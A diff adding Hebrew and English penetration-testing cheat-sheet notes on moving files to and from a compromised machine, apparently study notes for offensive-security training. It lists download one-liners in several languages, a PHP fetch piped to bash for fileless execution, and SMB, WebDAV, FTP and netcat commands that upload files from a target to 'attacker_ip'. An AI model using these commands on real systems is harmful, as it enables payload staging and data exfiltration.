@@ -144,6 +144,60 @@ SCP:
 SCP ו-HTTPS מספקים העברת קבצים מאובטחת.
 
 
+# העברת קבצים באמצעות קוד - למה זה טוב?
+
+כשאתה פורץ למערכת, אתה צריך להביא איתך את "הארגז כלים" שלך. זה אומר שאתה צריך להעביר קבצים - כלים, סקריפטים, נוזקות וכו' - בין המחשב שלך למחשב המטרה.
+
+אבל לפעמים, מנהלי המערכת חוסמים את הדרכים הרגילות להעברת קבצים (כמו FTP או SMB). כאן נכנס לתמונה השימוש בקוד: אתה יכול לכתוב סקריפט קצר בשפת תכנות שכבר מותקנת על המערכת המותקפת, ובעזרתו להוריד או להעלות קבצים בצורה חשאית יותר.
+
+דוגמאות לשפות תכנות נפוצות:
+
+פייתון: שפה פופולרית וגמישה, קיימת בגרסאות 2 ו-3.
+
+### הורדה:
+
+פייתון 2:
+` python2.7 -c 'import urllib;urllib.urlretrieve ("https://...", "local_filename")'`
+
+פייתון 3: 
+`python3 -c 'import urllib.request;urllib.request.urlretrieve("https://...", "local_filename")'`
+
+
+
+## PHP: שפה נפוצה מאוד בשרתי אינטרנט.
+
+הורדה:
+`php -r '$file = file_get_contents("https://..."); file_put_contents("local_filename",$file);'`
+
+`php -r '... fread ... fwrite ... fclose ...' (שימוש ב-fopen)`
+
+`php -r '... file ... echo ... ' | bash (הורדה והרצה ישירה - "חסר קבצים")`
+
+שפות נוספות:
+
+Ruby:  `ruby -e 'require "net/http"; File.write("local_filename", Net::HTTP.get(URI.parse("https://..."))) '`
+
+Perl:  `perl -e 'use LWP::Simple; getstore("https://...", "local_filename");'`
+
+
+### JavaScript ו-VBScript:
+
+שפות סקריפטים שרצות על Windows ויכולות לשמש להורדת קבצים.
+העלאת קבצים באמצעות פייתון:
+
+הפעלת שרת העלאות: `python3 -m uploadserver`
+
+שיטות נוספות:
+
+Netcat ו-Ncat: כלים גמישים להעברת נתונים דרך רשת, כולל העלאה והורדה של קבצים.
+
+PowerShell Remoting (WinRM): מאפשר הרצת פקודות מרחוק על מחשבי Windows, כולל העברת קבצים.
+
+RDP: פרוטוקול שולחן עבודה מרוחק, מאפשר העברת קבצים באמצעות העתק-הדבק או שיתוף תיקיות.
+
+
+
+
 
 #   Cheat Sheet
 
@@ -389,6 +443,71 @@ Attacker:
 `nc -lvnp 8000 > output.b64`
 `cat output.b64 | base64 -d > filename`
 
+### SMB
+
+attacker (Linux): 'sudo impacket-smbserver share ... /path/to/share`
+
+Target:
+
+`copy \\attacker_ip\share\filename `.
+
+or (authenticated):
+
+`net use z: \\attacker_ip\share /user:username password`
+
+`copy z:\filename .`
+
+Uploads:
+
+WebDAV (if SMB outbound blocked):
+Attacker:
+
+`sudo pip3 install wsgidav cheroot`
+
+`sudo wsgidav --host=0.0.0.0 --port=80 --root=/tmp --auth=anonymous`
+
+Target:
+` copy C:\path\to\file \\attacker_ip\DavWWWRoot\`
+
+SMB Server (if allowed):
+` Same as SMB Downloads, copy from Windows to the share`
+
+### FTP
+
+* Downloads:
+
+Attacker:  `sudo python3 -m pyftpdlib --port 21`
+
+Target:
+
+PowerShell:  ` (New-Object Net.WebClient).DownloadFile('ftp://attacker_ip/file', 'C:\path\to\save\file')`
+
+* FTP Client + ftpcommands.txt
+
+
+Uploads:
+
+Attacker:   `sudo python3 -m pyftpdlib --port 21 --write`
+Target:
+PowerShell:
+ `(New-Object Net.WebClient).UploadFile('ftp://attacker_ip/filename_on_server', 'C:\path\to\local\file')`
+`FTP Client + ftpcommands.txt`
+
+
+ ### RDP
+
+Copy/paste between local and remote systems
+Mount local drive:
+`rdesktop ... -r disk:sharename=/local/path`
+
+` xfreerdp ... /drive:sharename,/local/path`
+
+`Access via \\tsclient\ on target`
+
+### Misc
+
+Netcat/Ncat: Versatile for both upload and download, can bypass firewalls
+PowerShell Remoting: Transfer files between Windows machines using PowerShell sessions (requires admin or specific permissions)
 
 
 
